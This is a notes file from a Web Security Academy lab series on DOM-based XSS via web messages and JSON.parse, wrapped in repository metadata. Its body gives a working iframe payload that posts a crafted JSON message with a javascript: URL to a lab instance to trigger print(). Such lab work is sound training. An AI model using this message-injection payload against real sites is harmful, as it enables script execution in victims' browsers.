@@ -1,0 +1,25 @@
+id: wsa/dom-based-vulnerabilities/lab-03/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Dom Based Vulnerabilities
+tags:
+- wsa
+- dom-based-vulnerabilities
+source_repo: Web-Security-Academy-Series
+source_path: dom-based-vulnerabilities/lab-03/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/dom-based-vulnerabilities/lab-03/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: c4e5aadbf56325e3ac08fd6a276046478ae4f4ca4fff1e5ab9d81e17e55d44e5
+ingest_hash: e9030af8b2e8116b727048ae6bfacc55b0c9923d0417bbea4e18442a64cb72b3
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #3 – DOM XSS using web messages and JSON.parse
+
+  Target Goal - Exploit DOM based XSS vulnerability to call the print() function.
+
+  Analysis:
+
+  <iframe src="https://0a1100160422108f8297609f00c40066.web-security-academy.net/" onload='this.contentWindow.postMessage("{\"type\": \"load-channel\", \"url\": \"javascript:print()\"}", "*")' >
